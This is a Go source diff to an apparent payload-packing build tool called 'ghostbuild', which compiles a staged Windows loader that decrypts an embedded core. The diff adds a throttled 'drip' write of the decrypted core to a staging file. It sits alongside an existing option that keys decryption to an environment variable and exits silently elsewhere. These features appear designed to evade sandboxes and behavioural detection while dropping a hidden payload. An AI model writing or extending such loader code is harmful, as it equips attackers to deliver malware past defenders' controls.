@@ -43,6 +43,9 @@ const (
 	maxCoreSize       = 192 << 20
 	maxPackageSize    = 256 << 20
 	stage1MachineFlag = "-Wl,-e,stage1_entry"
+	// MaxDripDelayMs bounds the optional Stage-1 inter-chunk write pause.
+	MaxDripDelayMs = 1000
+	dripChunkBytes = 64 << 10
 )
 
 var envNameRE = regexp.MustCompile(`^[A-Za-z_][A-Za-z0-9_]*$`)
@@ -65,6 +68,9 @@ type Options struct {
 	// derives the same key, exiting silently when the environment differs.
 	EnvBindName  string
 	EnvBindValue string
+	// DripDelayMs pauses between 64 KiB chunks while Stage-1 writes the
+	// decrypted core to its staging file (0 disables; max MaxDripDelayMs).
+	DripDelayMs uint32
 	// WorkDir holds intermediate compiler outputs. Empty uses a temp dir
 	// that is removed before returning.
 	WorkDir string
@@ -79,6 +85,7 @@ type Result struct {
 	CoreBytes    int
 	PackageBytes int
 	EnvBound     bool
+	DripDelayMs  uint32
 }
 
 // FindCompiler locates a mingw-w64 compatible C compiler for Windows x64.
@@ -272,6 +279,9 @@ func Build(ctx context.Context, opts Options) (*Result, error) {
 	if strings.TrimSpace(opts.CorePath) == "" || strings.TrimSpace(opts.OutputPath) == "" {
 		return nil, errors.New("ghostbuild: CorePath and OutputPath are required")
 	}
+	if opts.DripDelayMs > MaxDripDelayMs {
+		return nil, fmt.Errorf("ghostbuild: drip_delay_ms must be <= %d", MaxDripDelayMs)
+	}
 	compiler, err := FindCompiler(opts.Compiler)
 	if err != nil {
 		return nil, err
@@ -341,8 +351,9 @@ func Build(ctx context.Context, opts Options) (*Result, error) {
 		"-fno-ident", "-fno-builtin", "-fno-tree-loop-distribute-patterns", "-mno-stack-arg-probe",
 		"-fPIC", "-shared", "-nostdlib", "-nodefaultlibs", stage1MachineFlag,
 		fmt.Sprintf("-Wl,--image-base,0x%x", stage1ImageBase),
-		"-I", commonDir, "-o", stage1Out, stage1Src,
 	}
+	stage1Args = append(stage1Args, stage1DripFlags(opts.DripDelayMs)...)
+	stage1Args = append(stage1Args, "-I", commonDir, "-o", stage1Out, stage1Src)
 	if err := runCompiler(ctx, compiler, stage1Args); err != nil {
 		return nil, fmt.Errorf("ghostbuild: compile stage1: %w", err)
 	}
@@ -396,5 +407,13 @@ func Build(ctx context.Context, opts Options) (*Result, error) {
 	return &Result{
 		OutputPath: opts.OutputPath, TotalBytes: len(final), Stage0Bytes: len(stage0Bytes),
 		Stage1Bytes: len(stage1Bytes), CoreBytes: len(coreBytes), PackageBytes: len(pkg), EnvBound: envBound,
+		DripDelayMs: opts.DripDelayMs,
 	}, nil
+}
+
+func stage1DripFlags(delayMs uint32) []string {
+	return []string{
+		fmt.Sprintf("-DCS_GHOST_DRIP_DELAY_MS=%du", delayMs),
+		fmt.Sprintf("-DCS_GHOST_DRIP_CHUNK_BYTES=%du", dripChunkBytes),
+	}
 }
